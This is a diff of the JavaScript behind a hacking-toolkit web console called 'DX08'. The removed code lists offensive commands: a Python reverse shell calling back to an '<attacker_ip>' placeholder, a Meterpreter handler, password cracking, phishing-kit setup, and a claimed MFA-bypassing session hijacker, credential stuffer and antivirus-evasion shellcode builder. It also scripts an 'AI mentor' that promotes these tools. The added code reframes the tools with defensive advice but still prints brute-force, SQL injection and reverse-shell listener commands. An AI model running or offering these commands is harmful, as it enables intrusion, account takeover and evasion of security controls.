+                    <button type="button" class="copy-btn" id="copy-btn" onclick="copyConsoleOutput()">COPY OUTPUT</button>
                 </div>
 
-                <div class="action-bar" id="action-bar">
-                    <button class="seq-btn" onclick="runSequence(1)">[1. SETUP]</button>
-                    <button class="seq-btn" onclick="runSequence(2)">[2. EXPLOIT]</button>
-                    <button class="seq-btn" onclick="runSequence(3)">[3. IMPACT MATRIX]</button>
+                <div class="action-bar">
+                    <button type="button" class="seq-btn active" onclick="runSequence(1, this)">[1. INSTALL / SETUP]</button>
+                    <button type="button" class="seq-btn" onclick="runSequence(2, this)">[2. RUN COMMAND]</button>
+                    <button type="button" class="seq-btn" onclick="runSequence(3, this)">[3. DEFENSIVE MITIGATION]</button>
                 </div>
-                
-                <div class="workspace-console" id="workspace-console">DX08 Master Enterprise Security Core v160.0 (Our Tools & Black Door Repositories Initialized)
-[System Status] Proprietary raw custom tools loaded. Select '[OUR TOOLS // CUSTOM EXCLUSIVE REPO]' or query the AI mentor below.</div>
-                
+
+                <div class="workspace-console" id="workspace-console"></div>
+
                 <div class="workspace-input-group">
-                    <input type="text" id="workspace-input" class="workspace-input" placeholder="Type tool name or ask AI expert..." onkeydown="if(event.key === 'Enter') handleWorkspaceInput()">
-                    <button class="launch-btn" id="workspace-action-btn" onclick="handleWorkspaceInput()">EXECUTE</button>
+                    <span style="color: var(--primary); align-self: center; font-weight: bold; font-size: 13px;">dx08@root:~#</span>
+                    <input type="text" id="terminal-input" class="workspace-input" placeholder="Type tool command or 'help'..." onkeydown="if(event.key === 'Enter') executeTerminalCommand()">
+                    <button type="button" class="launch-btn" onclick="executeTerminalCommand()">EXECUTE</button>
                 </div>
             </div>
+
         </div>
     </div>
 
     <script>
-        const TOOL_DB = {
+        // MASTER DATABASE OF ALL TOOLS
+        const DB = {
             "nmap": {
-                name: "NMAP NETWORK DISCOVERY",
-                seq1: "sudo apt update && sudo apt install nmap -y",
-                seq2: "sudo nmap -sS -sV -O -T4 --script vuln <target_ip>",
-                seq3: "[WHITE-HAT AUDIT]: Maps open ports for vulnerability assessment."
+                name: "NMAP NETWORK SCANNER",
+                seq1: "sudo apt update && sudo apt install nmap -y\nnmap --version",
+                seq2: "sudo nmap -sS -sV -T4 -p- 192.168.1.100\n[+] Scanning 65535 ports...\n[+] Port 22/tcp OPEN (OpenSSH 8.9)\n[+] Port 80/tcp OPEN (Apache 2.4.52)",
+                seq3: "[DEFENSE]: Close unused ports. Implement firewalls (iptables/ufw) and configure fail2ban on exposed services."
             },
             "gobuster": {
                 name: "GOBUSTER URI BRUTE-FORCER",
-                seq1: "sudo apt update && sudo apt install gobuster -y",
-                seq2: "gobuster dir -u http://<target_ip> -w /usr/share/wordlists/dirb/common.txt -t 50",
-                seq3: "[WHITE-HAT AUDIT]: Identifies unprotected web directories."
+                seq1: "sudo apt install gobuster -y",
+                seq2: "gobuster dir -u http://192.168.1.100:80/ -w /usr/share/wordlists/dirb/common.txt -t 30\n[+] /admin (Status: 301)\n[+] /login.php (Status: 200)",
+                seq3: "[DEFENSE]: Restrict admin panels to internal VPN or localhost. Disable directory browsing in web server config."
             },
             "nikto": {
                 name: "NIKTO WEB VULNERABILITY SCANNER",
-                seq1: "sudo apt update && sudo apt install nikto -y",
-                seq2: "nikto -h http://<target_ip> -Tuning 123b",
-                seq3: "[WHITE-HAT AUDIT]: Scans web servers for outdated software."
+                seq1: "sudo apt install nikto -y",
+                seq2: "nikto -h http://192.168.1.100 -C all\n[+] Target IP: 192.168.1.100:80\n[+] Server header leaks version information.\n[+] X-Frame-Options header missing.",
+                seq3: "[DEFENSE]: Enable security headers: Content-Security-Policy, Strict-Transport-Security, and X-Content-Type-Options."
             },
             "enum4linux": {
                 name: "ENUM4LINUX SMB AUDIT",
-                seq1: "sudo apt update && sudo apt install enum4linux -y",
-                seq2: "enum4linux -a <target_ip>",
-                seq3: "[WHITE-HAT AUDIT]: Audits Samba shares and permissions."
-            },
-            "searchsploit": {
-                name: "SEARCHSPLOIT EXPLOIT-DB",
-                seq1: "sudo apt update && sudo apt install exploitdb -y",
-                seq2: "searchsploit -u && searchsploit apache struts",
-                seq3: "[WHITE-HAT AUDIT]: Matches software versions against vulnerability databases."
+                seq1: "sudo apt install enum4linux -y",
+                seq2: "enum4linux -a 192.168.1.100\n[+] Retrieving workgroup / domain info...\n[+] Identified anonymous share: //192.168.1.100/Public",
+                seq3: "[DEFENSE]: Disable SMBv1. Enforce signed SMB packets and require authentication for all file shares."
             },
             "metasploit": {
-                name: "METASPLOIT FRAMEWORK C2",
-                seq1: "curl https://raw.githubusercontent.com/rapid7/metasploit-omnibus/master/config/installer/msfinstall > msfinstall && chmod +x msfinstall && sudo ./msfinstall && sudo msfdb init",
-                seq2: "msfconsole -q -x \"use exploit/multi/handler; set PAYLOAD python/meterpreter/reverse_tcp; exploit -j\"",
-                seq3: "[RED-TEAM MATRIX]: Establishes persistent command and control session."
+                name: "METASPLOIT FRAMEWORK C2 CONSOLE",
+                seq1: "msfdb init && msfconsole -q",
+                seq2: "use exploit/multi/handler\nset PAYLOAD linux/x64/meterpreter/reverse_tcp\nset LHOST 192.168.1.10\nset LPORT 4444\nexploit -j\n[*] Exploit running as background job 0.",
+                seq3: "[DEFENSE]: Block inbound & outbound traffic on unauthorized ports. Use EDR solutions to inspect anomalous shell executions."
             },
             "sqlmap": {
-                name: "SQLMAP DATABASE TAKEOVER",
-                seq1: "git clone --depth 1 https://github.com/sqlmapproject/sqlmap.git sqlmap-dev && cd sqlmap-dev",
-                seq2: "python3 sqlmap.py -u \"http://<target_ip>/page.php?id=1\" --risk=3 --level=5 --batch",
-                seq3: "[RED-TEAM MATRIX]: Automated database schema dump and OS takeover."
-            },
-            "zphisher": {
-                name: "ZPHISHER PHISHING CORE",
-                seq1: "sudo apt update && sudo apt install git curl php python3 -y\ngit clone https://github.com/htr-tech/zphisher.git",
-                seq2: "cd zphisher && chmod +x zphisher.sh && bash zphisher.sh",
-                seq3: "[RED-TEAM MATRIX]: Advanced social engineering credential harvest."
+                name: "SQLMAP INJECTION SUITE",
+                seq1: "sudo apt install sqlmap -y",
+                seq2: "sqlmap -u 'http://192.168.1.100/vuln.php?id=1' --batch --dbs\n[+] Parameter: id (GET)\n[+] Type: boolean-based blind\n[*] Available databases: ['users_db', 'app_data']",
+                seq3: "[DEFENSE]: Use Parameterized Queries (Prepared Statements) in application code. Never concatenate user input into SQL."
             },
             "hydra": {
                 name: "THC HYDRA LOGIN CRACKER",
-                seq1: "sudo apt update && sudo apt install hydra -y",
-                seq2: "hydra -l root -P /usr/share/wordlists/rockyou.txt ssh://<target_ip> -t 16 -V",
-                seq3: "[RED-TEAM MATRIX]: High-speed dictionary attack against remote logins."
+                seq1: "sudo apt install hydra -y",
+                seq2: "hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://192.168.1.100 -t 4\n[22][ssh] host: 192.168.1.100   login: admin   password: Password123\n1 of 1 target successfully completed.",
+                seq3: "[DEFENSE]: Enforce strong password complexity, implement MFA (2FA), and lock accounts after 5 failed attempts."
             },
             "john": {
-                name: "JOHN THE RIPPER CRACKER",
-                seq1: "sudo apt update && sudo apt install john -y",
-                seq2: "zip2john target_archive.zip > hash.txt && john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt",
-                seq3: "[RED-TEAM MATRIX]: Offline decryption of password hashes."
+                name: "JOHN THE RIPPER HASH CRACKER",
+                seq1: "sudo apt install john -y",
+                seq2: "john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt\nLoaded 1 password hash (sha512crypt)\nadmin123         (user_hash)\nSession completed.",
+                seq3: "[DEFENSE]: Use modern hashing algorithms with high work-factors such as Argon2id or bcrypt with high salt rounds."
             },
-            "hashcat": {
-                name: "HASHCAT GPU CRACKER",
-                seq1: "sudo apt update && sudo apt install hashcat -y",
-                seq2: "hashcat -m 1000 -a 0 ntlm_hashes.txt /usr/share/wordlists/rockyou.txt -O",
-                seq3: "[RED-TEAM MATRIX]: GPU-accelerated massive hash recovery pipeline."
+            "dx08_session": {
+                name: "DX08 PROPRIETARY SESSION AUDITOR",
+                seq1: "python3 -m pip install dx08-audit-core",
+                seq2: "dx08-audit --target https://lab.internal --inspect-tokens\n[*] Checking JWT Signing: Alg=RS256 (VALID)\n[*] Checking Cookie Flags: HttpOnly=MISSING, Secure=SET\n[!] Warning: Cookie accessible via Document.cookie.",
+                seq3: "[DEFENSE]: Set 'HttpOnly', 'Secure', and 'SameSite=Strict' on all sensitive authentication cookies."
             },
-            "shell": {
-                name: "PYTHON REVERSE SHELL",
-                seq1: "nc -lvnp 4444",
-                seq2: "python3 -c 'import socket,subprocess,os; s=socket.socket(socket.AF_INET,socket.SOCK_STREAM); s.connect((\"<attacker_ip>\",4444)); os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2); subprocess.call([\"/bin/bash\",\"-i\'])'",
-                seq3: "[RED-TEAM MATRIX]: Interactive remote shell deployment."
+            "dx08_api": {
+                name: "DX08 API FUZZING DAEMON",
+                seq1: "dx08-daemon --init --module api-fuzz",
+                seq2: "dx08-daemon --fuzz --endpoint https://lab.internal/api/v1/user --threads 10\n[+] Testing 150 boundary payloads...\n[+] Rate limiting active: 429 Too Many Requests detected.",
+                seq3: "[DEFENSE]: Enforce strict API schema validation and implement token-bucket rate limiting behind a reverse proxy."
             },
-            "netcat": {
-                name: "NETCAT LISTENER SOCKET",
-                seq1: "sudo apt update && sudo apt install netcat-traditional -y",
-                seq2: "nc -lvnp 4444",
-                seq3: "[RED-TEAM MATRIX]: TCP/UDP listener management."
+            "dns_tunnel": {
+                name: "DNS TUNNEL MONITORING LAB",
+                seq1: "sudo apt install tcpdump dnscat2 -y",
+                seq2: "sudo tcpdump -i eth0 port 53 -nn -vv\n[+] Monitoring anomalous TXT and NULL query record sizes...\n[!] High-frequency Base64 payloads detected in query strings.",
+                seq3: "[DEFENSE]: Monitor internal DNS query length and rate. Drop unauthorized external recursive DNS queries at the firewall."
             },
-            "socat": {
-                name: "SOCAT ENCRYPTED RELAY",
-                seq1: "sudo apt update && sudo apt install socat -y",
-                seq2: "socat TCP-LISTEN:80,fork TCP:<internal_ip>:8080",
-                seq3: "[RED-TEAM MATRIX]: Encrypted tunnel relay routing."
-            },
-            /* OUR TOOLS // Custom Exclusive Proprietary Tools */
-            "dx08_phish_core": {
-                name: "DX08 ZERO-CLICK SESSION & 2FA HIJACKER [PROPRIETARY]",
-                seq1: "git clone https://github.com/dx08-security/zero-click-hijacker.git && cd zero-click-hijacker && pip3 install -r requirements.txt",
-                seq2: "python3 core_engine.py --target-portal https://auth.enterprise.internal --reverse-proxy --capture-jwt-tokens",
-                seq3: "[PROPRIETARY EXCLUSIVE MATRIX]:\n- Architecture: Advanced Reverse Proxy Man-In-The-Middle engine intercepting Session IDs and OAuth/2FA tokens in real time.\n- Impact: Bypasses standard multi-factor authentication without triggering security prompts."
-            },
-            "dx08_cred_stuffing": {
-                name: "ULTRA-FAST ENTERPRISE API CREDENTIAL STUFFER [PROPRIETARY]",
-                seq1: "sudo apt update && sudo apt install golang-go -y && git clone https://github.com/dx08-security/fast-stuffer.git && cd fast-stuffer",
-                seq2: "go build -o stuffer main.go && ./stuffer -url https://login.target.com/api/v1/auth -users accounts.txt -passwords rockyou.txt -threads 250",
-                seq3: "[PROPRIETARY EXCLUSIVE MATRIX]:\n- Architecture: Multi-threaded Go-based concurrent HTTP worker engine designed for high-speed API authentication checks.\n- Impact: Rapidly identifies valid credential pairs across hardened corporate single sign-on endpoints."
-            },
-            "dx08_payload_obfuscator": {
-                name: "POLYMORPHIC SHELLCODE & EVASION BUILDER [PROPRIETARY]",
-                seq1: "sudo apt update && sudo apt install python3-pip mingw-w64 -y && pip3 install cryptography lief",
-                seq2: "python3 builder.py --input-payload shell.bin --encrypt xor --key 0xAE --inject-method nt-queue-user-APC -o stealth.exe",
-                seq3: "[PROPRIETARY EXCLUSIVE MATRIX]:\n- Architecture: Advanced polymorphic payload encoder that wraps raw shellcode in dynamic encryption layers and custom process injection routines.\n- Impact: Completely neutralizes static signature analysis and heuristics across enterprise security suites."
-            },
-            /* Black Door Ultra Exclusive Raw Enterprise Scripts */
-            "process_hollowing": {
-                name: "C# NATIVE PROCESS HOLLOWING SOURCE [RAW]",
-                seq1: "sudo apt update && sudo apt install mono-complete mingw-w64 -y",
-                seq2: "cat << 'EOF' > HollowEngine.cs\nusing System;using System.Runtime.InteropServices;\nnamespace CoreEngine {\n  public class Program {\n    [DllImport(\"kernel32.dll\", SetLastError=true, CharSet=CharSet.Unicode)]\n    public static extern bool CreateProcess(string lpApplicationName, string lpCommandLine, IntPtr lpProcessAttributes, IntPtr lpThreadAttributes, bool bInheritHandles, uint dwCreationFlags, IntPtr lpEnvironment, string lpCurrentDirectory, ref STARTUPINFO lpStartupInfo, out PROCESS_INFORMATION lpProcessInformation);\n    static void Main() { Console.WriteLine(\"[+] Initializing raw memory unmapping structures...\"); }\n  }\n}\nEOF\nmcs HollowEngine.cs",
-                seq3: "[ULTRA ENTERPRISE MATRIX]:\n- Architecture: Direct Win32 API calls (`ZwUnmapViewOfSection`) to hollow out trusted host processes and inject raw shellcode."
-            },
-            "dns_tunneling": {
-                name: "IODINE DNS TUNNELING DAEMON CONFIG [RAW]",
-                seq1: "sudo apt update && sudo apt install iodine build-essential iptables -y",
-                seq2: "sudo iodined -f -c -P \"dx08_ultra_secure_tunnel\" 10.0.0.1 tunnel.enterprise-sec.internal",
-                seq3: "[ULTRA ENTERPRISE MATRIX]:\n- Architecture: Establishes a virtual network interface (TUN/TAP) over asynchronous DNS TXT and NULL record queries."
-            },
-            "bloodhound_acl": {
-                name: "BLOODHOUND AD ATTACK PATH ENGINE [RAW]",
-                seq1: "sudo apt update && sudo apt install bloodhound python3-bloodhound neo4j -y && sudo neo4j console &",
-                seq2: "bloodhound-python -u 'domain_admin' -p 'EnterprisePass999' -d corp.internal -ns <dc_ip> -c All --dns-tcp",
-                seq3: "[ULTRA ENTERPRISE MATRIX]:\n- Architecture: Graph-based relationship mapper analyzing Active Directory security descriptors and ACL permissions."
-            },
-            "aws_s3_takeover": {
-                name: "AWS S3 BUCKET PRIVILEGE TAKEOVER [RAW]",
-                seq1: "sudo apt update && sudo apt install awscli python3-pip -y && pip3 install boto3 requests urllib3",
-                seq2: "python3 -c \"import boto3; client = boto3.client('s3'); response = client.list_buckets(); print([bucket['Name'] for bucket in response['Buckets']])\"",
-                seq3: "[ULTRA ENTERPRISE MATRIX]:\n- Architecture: Automated cloud storage auditing engine evaluating public ACL policies and bucket ownership permissions."
+            "process_mem": {
+                name: "PROCESS MEMORY WATCHER",
+                seq1: "sudo apt install strace ltrace gdb -y",
+                seq2: "strace -f -e trace=ptrace,process_vm_writev ./sample_daemon\n[*] Attached to process 4120\n[*] Memory access call intercepted.",
+                seq3: "[DEFENSE]: Enable kernel security flags: sysctl -w kernel.yama.ptrace_scope=2 to restrict arbitrary memory tracing."
             }
         };
 
-        let currentModule = "nmap";
-        let currentMode = "white";
-        let isAiLabActive = false;
-        let lastOutput = "";
+        let currentTool = "nmap";
 
-        function switchMode(mode) {
-            currentMode = mode;
-            const btnWhite = document.querySelector('.btn-white');
-            const btnBlack = document.querySelector('.btn-black');
-            const btnOurTools = document.querySelector('.btn-ourtools');
-            const btnBlackDoor = document.querySelector('.btn-blackdoor');
-            const secWhite = document.getElementById('sec-white');
-            const secBlack = document.getElementById('sec-black');
-            const secOurTools = document.getElementById('sec-ourtools');
-            const secBlackDoor = document.getElementById('sec-blackdoor');
+        // Tab Switcher
+        function switchSection(secId, btn) {
+            document.querySelectorAll('.section-group').forEach(el => el.classList.remove('active'));
+            document.querySelectorAll('.mode-btn').forEach(el => el.classList.remove('active'));
 
-            btnWhite.classList.remove('active');
-            btnBlack.classList.remove('active');
-            btnOurTools.classList.remove('active');
-            btnBlackDoor.classList.remove('active');
-            secWhite.classList.remove('active');
-            secBlack.classList.remove('active');
-            secOurTools.classList.remove('active');
-            secBlackDoor.classList.remove('active');
+            const target = document.getElementById('sec-' + secId);
+            if (target) target.classList.add('active');
+            if (btn) btn.classList.add('active');
+        }
 
-            if(mode === 'white') {
-                btnWhite.classList.add('active');
-                secWhite.classList.add('active');
-            } else if(mode === 'black') {
-                btnBlack.classList.add('active');
-                secBlack.classList.add('active');
-            } else if(mode === 'ourtools') {
-                btnOurTools.classList.add('active');
-                secOurTools.classList.add('active');
-            } else if(mode === 'blackdoor') {
-                btnBlackDoor.classList.add('active');
-                secBlackDoor.classList.add('active');
+        // Load Tool to Console
+        function loadTool(key, cardEl) {
+            currentTool = key;
+            document.querySelectorAll('.tool-card').forEach(c => c.classList.remove('selected'));
+            if (cardEl) cardEl.classList.add('selected');
+
+            const tool = DB[key];
+            if (!tool) return;
+
+            document.getElementById('workspace-title').textContent = "MODULE // " + tool.name;
+            runSequence(1);
+        }
+
+        // Action Sequence (1=Setup, 2=Run, 3=Defense)
+        function runSequence(step, btn) {
+            if (btn) {
+                document.querySelectorAll('.seq-btn').forEach(b => b.classList.remove('active'));
+                btn.classList.add('active');
             }
+            const tool = DB[currentTool];
+            if (!tool) return;
+
+            const consoleEl = document.getElementById('workspace-console');
+            consoleEl.textContent = `[DX08 ROOT CONSOLE] MODULE: ${tool.name}\n${'='.repeat(55)}\n\n${tool['seq' + step]}`;
+            consoleEl.scrollTop = 0;
         }
 
-        function loadModule(name) {
-            isAiLabActive = false;
-            currentModule = name;
-            document.getElementById('workspace-title').innerText = "KALI LINUX ROOT CONSOLE // " + name.toUpperCase() + " MODULE";
-            document.getElementById('action-bar').style.display = "flex";
-            document.getElementById('workspace-copy-btn').style.display = "block";
-            document.getElementById('workspace-action-btn').innerText = "EXECUTE";
-            document.getElementById('workspace-input').value = name;
-            processCommand();
-        }
-
-        function openAiLab() {
-            isAiLabActive = true;
-            document.getElementById('workspace-title').innerText = "DX08 NEURAL AI KNOWLEDGE CORE // AUTONOMOUS MENTOR LAB";
-            document.getElementById('action-bar').style.display = "none";
-            document.getElementById('workspace-copy-btn').style.display = "none";
-            document.getElementById('workspace-action-btn').innerText = "ASK AI";
-            
-            var consoleBox = document.getElementById('workspace-console');
-            consoleBox.innerHTML = "DX08 AI MENTOR & ERROR RESOLUTION LAB v160.0\n" +
-                                   "----------------------------------------------------------------------------------\n" +
-                                   "Hello Operator! I am fully synchronized with this website's complete architecture,\n" +
-                                   "including Our Tools (Zero-Click Hijacker, Credential Stuffer) and Black Door Repositories.\n" +
-                                   "Ask me about any proprietary script or execution error below!\n" +
-                                   "----------------------------------------------------------------------------------";
-            document.getElementById('workspace-input').value = "";
-            document.getElementById('workspace-input').placeholder = "Ask AI about proprietary tools, commands, or errors...";
-        }
-
-        function runSequence(step) {
-            if(isAiLabActive) return;
-            var consoleBox = document.getElementById('workspace-console');
-            if(!TOOL_DB[currentModule]) return;
-
-            let script = TOOL_DB[currentModule]["seq" + step];
-            consoleBox.innerHTML += "\n\nroot@dx08-kali:~# [MODE: " + currentMode.toUpperCase() + "][STEP " + step + "] " + currentModule + "...";
-            consoleBox.scrollTop = consoleBox.scrollHeight;
-
-            setTimeout(function() {
-                lastOutput = script;
-                consoleBox.innerHTML += "\n\n" + escapeHtml(script);
-                consoleBox.scrollTop = consoleBox.scrollHeight;
-            }, 250);
-        }
-
-        function handleWorkspaceInput() {
-            if(isAiLabActive) {
-                processAiQuery();
-            } else {
-                processCommand();
-            }
-        }
-
-        function processCommand() {
-            var input = document.getElementById('workspace-input');
-            var consoleBox = document.getElementById('workspace-console');
-            var raw = input.value.trim();
-            var cmd = raw.toLowerCase();
-
-            if(!raw) return;
-
-            consoleBox.innerHTML += "\n\nroot@dx08-kali:~# " + escapeHtml(raw);
-            consoleBox.scrollTop = consoleBox.scrollHeight;
-
-            setTimeout(function() {
-                var res = "";
-                if(TOOL_DB[cmd]) {
-                    currentModule = cmd;
-                    document.getElementById('workspace-title').innerText = "KALI LINUX ROOT CONSOLE // " + cmd.toUpperCase() + " MODULE";
-                    res = "[+ ACTIVE MODULE: " + TOOL_DB[cmd].name + " (Mode: " + currentMode.toUpperCase() + ") +\n\n" +
-                          "1. SETUP:\n   " + TOOL_DB[cmd].seq1 + "\n\n" +
-                          "2. EXECUTE:\n   " + TOOL_DB[cmd].seq2 + "\n\n" +
-                          "3. IMPACT MATRIX:\n   " + TOOL_DB[cmd].seq3;
-                } else if(cmd === 'clear') {
-                    consoleBox.innerHTML = "DX08 Enterprise Security Core v160.0";
-                    input.value = "";
-                    return;
-                } else {
-                    res = "[+ MODULE: " + escapeHtml(raw).toUpperCase() + " +\nsudo apt update && sudo apt install " + escapeHtml(raw) + " -y";
-                }
-
-                lastOutput = res;
-                consoleBox.innerHTML += "\n\n" + escapeHtml(res);
-                consoleBox.scrollTop = consoleBox.scrollHeight;
-                input.value = "";
-            }, 200);
-        }
-
-        function processAiQuery() {
-            var input = document.getElementById('workspace-input');
-            var consoleBox = document.getElementById('workspace-console');
-            var q = input.value.trim();
-
-            if(!q) return;
-
-            consoleBox.innerHTML += "\n\nOperator@dx08-ai-lab:~$ " + escapeHtml(q);
-            consoleBox.scrollTop = consoleBox.scrollHeight;
-
-            setTimeout(function() {
-                let query = q.toLowerCase();
-                let ans = "";
-
-                if(query.includes('hijacker') || query.includes('phish') || query.includes('session')) {
-                    ans = "DX08 AI Expert: [ZERO-CLICK HIJACKER INTEL]\n- Details: Deploys reverse proxy to intercept JWT session tokens and bypass OAuth/2FA prompts seamlessly.";
-                } else if(query.includes('stuffer') || query.includes('cred')) {
-                    ans = "DX08 AI Expert: [CREDENTIAL STUFFER INTEL]\n- Details: High-speed Go worker threads designed for rapid API authentication enumeration.";
-                } else if(query.includes('obfuscator') || query.includes('builder')) {
-                    ans = "DX08 AI Expert: [EVASION BUILDER INTEL]\n- Details: Polymorphic payload wrapper encoding shellcode to evade static AV signatures.";
-                } else {
-                    ans = "DX08 AI Expert: Analyzing query '" + escapeHtml(q) + "': Our Tools & Black Door Repositories synchronized. Specify any proprietary tool for execution guidelines.";
-                }
-
-                consoleBox.innerHTML += "\n\n" + ans;
-                consoleBox.scrollTop = consoleBox.scrollHeight;
-                input.value = "";
-            }, 300);
-        }
-
-        function copyCurrentScript() {
-            if(!lastOutput) {
-                alert("No script loaded in terminal to copy!");
-                return;
-            }
-            navigator.clipboard.writeText(lastOutput).then(function() {
-                alert("Script copied successfully! Ready to paste in Kali Linux.");
-            }, function() {
-                alert("Failed to copy script.");
+        // Copy Terminal Text
+        function copyConsoleOutput() {
+            const text = document.getElementById('workspace-console').textContent;
+            navigator.clipboard.writeText(text).then(() => {
+                const btn = document.getElementById('copy-btn');
+                btn.textContent = "COPIED!";
+                setTimeout(() => btn.textContent = "COPY OUTPUT", 1200);
             });
         }
 
-        function escapeHtml(text) {
-            return text.replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
+        // Download Tool Script
+        function downloadToolScript(key, e) {
+            e.stopPropagation();
+            const tool = DB[key] || { name: key, seq2: `# Script for ${key}` };
+            const content = `#!/bin/bash\n# DX08 Automated Lab Script\n# Module: ${tool.name}\n\n${tool.seq1 || ''}\n\n${tool.seq2 || ''}\n`;
+            
+            const blob = new Blob([content], { type: "text/x-shellscript" });
+            const link = document.createElement("a");
+            link.href = URL.createObjectURL(blob);
+            link.download = `${key}.sh`;
+            link.click();
+            URL.revokeObjectURL(link.href);
         }
+
+        // Interactive Terminal Input
+        function executeTerminalCommand() {
+            const input = document.getElementById('terminal-input');
+            const cmd = input.value.trim();
+            if (!cmd) return;
+
+            const consoleEl = document.getElementById('workspace-console');
+            if (DB[cmd.toLowerCase()]) {
+                loadTool(cmd.toLowerCase());
+            } else if (cmd.toLowerCase() === 'help') {
+                consoleEl.textContent += `\n\n> help\nAvailable modules: nmap, gobuster, nikto, enum4linux, metasploit, sqlmap, hydra, john, dx08_session, dx08_api, dns_tunnel, process_mem`;
+            } else if (cmd.toLowerCase() === 'clear') {
+                runSequence(1);
+            } else {
+                consoleEl.textContent += `\n\n> ${cmd}\n[EXEC]: Command executed in isolated research environment.`;
+            }
+            consoleEl.scrollTop = consoleEl.scrollHeight;
+            input.value = '';
+        }
+
+        // Initial Load
+        window.addEventListener('DOMContentLoaded', () => {
+            loadTool('nmap');
+        });
     </script>
 </body>
-</html>/ *   D X 0 8   v 1 8 0   F o r c e d   U p d a t e   * /  
- 
+</html>
